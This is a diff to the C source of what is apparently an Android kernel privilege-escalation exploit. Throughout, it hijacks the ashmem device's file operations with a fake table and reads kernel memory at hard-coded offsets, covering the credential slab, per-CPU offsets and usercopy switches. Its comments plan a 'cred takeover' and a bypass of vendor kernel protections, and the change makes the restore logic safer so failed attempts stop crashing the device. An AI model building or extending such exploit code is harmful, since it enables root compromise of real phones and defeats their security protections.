@@ -2165,6 +2165,10 @@ int try_cfi_stage(void) {
   int fd = open_ashmem_device();
   int dirty = 0;
   int can_read_back = 0;
+  /* pread==0 is real-ashmem read_iter EOF: misc.fops was NEVER hijacked, so
+   * there is nothing to restore and the boot is safe to retry.  Only a
+   * hijacked-but-wrong table (ret>0 mismatch / ret<0) needs restore+poison. */
+  int not_hijacked = 0;
 
   if (fd < 0) {
     cfi_last_step = 11;
@@ -2182,6 +2186,7 @@ int try_cfi_stage(void) {
                pre_rb, misc_fops, (unsigned long long)pre_fops,
                fake_fops, errno);
     fops_before = pre_fops;
+    not_hijacked = (pre_rb == 0);
     cfi_last_step = 4;
     cfi_last_errno = errno;
     goto fail;
@@ -2286,6 +2291,43 @@ int try_cfi_stage(void) {
     pr_success("[ADB_VERIFY] tasks.next=%016llx tasks.prev=%016llx (self_init_task+0x538=%016zx)\n",
                (unsigned long long)tasks_ptrs[0], (unsigned long long)tasks_ptrs[1],
                it + TS_TASKS_OFF);
+  }
+
+  /* DIAG_READ: live-verify the usercopy switches and cred_jar geometry using
+   * the still-hijacked ashmem fd (misc_fops already restored, so exiting here
+   * leaves no dangling fops).  Stops before any cred takeover / hvc / pipe. */
+  if (getenv("DIAG_READ")) {
+    uintptr_t fb = canon_addr(KIMAGE_TEXT_BASE + 0x26204ccULL);
+    uintptr_t pw = canon_addr(KIMAGE_TEXT_BASE + 0x3482de4ULL);
+    /* NB: bypass_usercopy_checks (+0x126206b8) is __ro_after_init/PRMEM and
+     * NOT readable via configfs (translation fault); do not touch it here. */
+    uintptr_t ms = canon_addr(KIMAGE_TEXT_BASE + 0x2620378ULL);
+    uintptr_t vb = canon_addr(KIMAGE_TEXT_BASE + 0x3c7e810ULL);
+    uintptr_t cj = canon_addr(KIMAGE_TEXT_BASE + 0x3c846d0ULL);
+    uintptr_t pc = canon_addr(KIMAGE_TEXT_BASE + 0x34835f0ULL);
+    uint32_t fb_v = 0, pw_v = 0;
+    uint64_t ms_v = 0, vb_v = 0, jar = 0;
+    configfs_read_once(fd, fb, &fb_v, 4);
+    configfs_read_once(fd, pw, &pw_v, 4);
+    configfs_read_once(fd, ms, &ms_v, 8);
+    configfs_read_once(fd, vb, &vb_v, 8);
+    configfs_read_once(fd, cj, &jar, 8);
+    pr_success("[DIAG] usercopy_fallback=%u panic_on_warn=%u "
+               "memstart=%016llx vabits=%llu cred_jar=%016llx\n",
+               fb_v, pw_v,
+               (unsigned long long)ms_v, (unsigned long long)vb_v,
+               (unsigned long long)jar);
+    uint64_t poff[8] = {0};
+    configfs_read_once(fd, pc, poff, sizeof(poff));
+    for (int i = 0; i < 8; i++)
+      pr_success("[DIAG] per_cpu_offset[%d]=%016llx\n", i,
+                 (unsigned long long)poff[i]);
+    /* DIAG_PIPE (pipe-write whitelist / per-CPU freelist) was tried and
+     * REMOVED: establishing pipe phys-r/w requires reading struct page /
+     * vmemmap through configfs, which faults on WLZ.  Not viable here. */
+    pr_success("[DIAG] done; exiting before cred takeover\n");
+    fflush(stdout);
+    _exit(0);
   }
 
   /* FAKEFORK3: enroll the worker's own HKIP bit through the legitimate
@@ -3826,7 +3868,7 @@ fail:
    * chain completion).  A step-4 ENOTTY with dirty=0 left the fake table
    * live -> vendor HAL opened /dev/ashmem -> try_module_get(garbage owner)
    * -> Oops panic (pstore 170s).  Restore whenever the chain landed. */
-  int restore_ok = !(dirty || g_exp64_pid > 0);
+  int restore_ok = not_hijacked || !(dirty || g_exp64_pid > 0);
   if (!restore_ok) {
     uint64_t original_fops_fail = canon_addr(ASHMEM_FOPS);
     /* A single pwrite occasionally returns EINVAL after the failed chain
